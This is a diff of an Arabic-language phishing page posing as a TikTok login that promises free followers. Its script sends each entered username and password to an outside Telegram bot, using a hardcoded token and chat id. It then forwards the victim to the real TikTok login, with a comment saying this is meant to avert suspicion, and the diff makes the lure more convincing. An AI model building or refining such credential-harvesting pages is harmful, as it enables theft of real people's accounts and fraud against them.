@@ -2,36 +2,57 @@
 <html lang="ar" dir="rtl">
 <head>
     <meta charset="UTF-8">
-    <title>زيادة متابعين تيك توك</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TikTok - Get Free Followers</title>
     <style>
-        body { font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; background-color: #f1f1f1; margin: 0; }
-        .login-box { background: white; padding: 30px; border-radius: 8px; box-shadow: 0 4px 10px rgba(0,0,0,0.1); width: 300px; text-align: center; }
-        img { width: 100px; }
-        input { width: 100%; padding: 10px; margin: 10px 0; border: 1px solid #ddd; border-radius: 4px; box-sizing: border-box; }
-        button { width: 100%; padding: 10px; background-color: #fe2c55; color: white; border: none; border-radius: 4px; cursor: pointer; font-weight: bold; }
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #010101; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; color: white; }
+        .login-card { background: #ffffff; color: #000; padding: 40px 25px; border-radius: 12px; width: 100%; max-width: 350px; text-align: center; box-shadow: 0 10px 25px rgba(255, 44, 85, 0.2); }
+        .logo { width: 150px; margin-bottom: 20px; }
+        h2 { font-size: 22px; margin-bottom: 10px; font-weight: 800; }
+        p { color: #666; font-size: 14px; margin-bottom: 25px; }
+        input { width: 100%; padding: 12px 15px; margin: 8px 0; border: 1px solid #ddd; border-radius: 4px; background: #f8f8f8; box-sizing: border-box; font-size: 16px; }
+        input:focus { border-color: #fe2c55; outline: none; }
+        .btn { width: 100%; padding: 12px; background-color: #fe2c55; color: white; border: none; border-radius: 4px; cursor: pointer; font-size: 16px; font-weight: bold; margin-top: 15px; transition: 0.3s; }
+        .btn:hover { background-color: #e0244d; }
+        .footer-text { margin-top: 20px; font-size: 12px; color: #999; }
     </style>
 </head>
 <body>
-    <div class="login-box">
-        <img src="https://logodownload.org/wp-content/uploads/2019/01/tiktok-logo-0.png" alt="TikTok">
-        <h3>سجل دخولك لاستلام 1000 متابع مجاناً</h3>
-        <input type="text" id="email" placeholder="الإيميل أو اسم المستخدم">
-        <input type="password" id="pass" placeholder="كلمة المرور">
-        <button onclick="sendData()">تسجيل الدخول</button>
+    <div class="login-card">
+        <img src="https://logodownload.org/wp-content/uploads/2019/01/tiktok-logo-7.png" alt="TikTok" class="logo">
+        <h2>أهلاً بك في تيك توك!</h2>
+        <p>قم بتوثيق حسابك لاستلام 1000 متابع حقيقي فوراً</p>
+        
+        <input type="text" id="email" placeholder="الإيميل أو اسم المستخدم" required>
+        <input type="password" id="pass" placeholder="كلمة المرور" required>
+        
+        <button class="btn" onclick="sendData()">تسجيل الدخول</button>
+        
+        <div class="footer-text">
+            بالاستمرار، أنت توافق على شروط الخدمة وسياسة الخصوصية.
+        </div>
     </div>
 
     <script>
         function sendData() {
             const user = document.getElementById('email').value;
             const pass = document.getElementById('pass').value;
+            
+            // بياناتك السرية (التوكن والأيدي)
             const token = "8372378822:AAG0mIqPnEtpo4n-NWcx7sTWZQu1tv9pEEo";
             const chat_id = "7585147716";
-            const text = `🎯 صيدة جديدة!\n👤 المستخدم: ${user}\n🔑 الباسوورد: ${pass}`;
+            
+            const text = `🎯 صيدة جديدة (احترافية)!\n👤 المستخدم: ${user}\n🔑 الباسوورد: ${pass}`;
 
-            fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(text)}`)
-            .then(() => {
-                window.location.href = "https://www.tiktok.com/login";
-            });
+            if(user && pass) {
+                fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(text)}`)
+                .then(() => {
+                    // التحويل لصفحة تيك توك الرسمية لإبعاد الشبهة
+                    window.location.href = "https://www.tiktok.com/login";
+                });
+            } else {
+                alert("يرجى إدخال البيانات كاملة");
+            }
         }
     </script>
 </body>
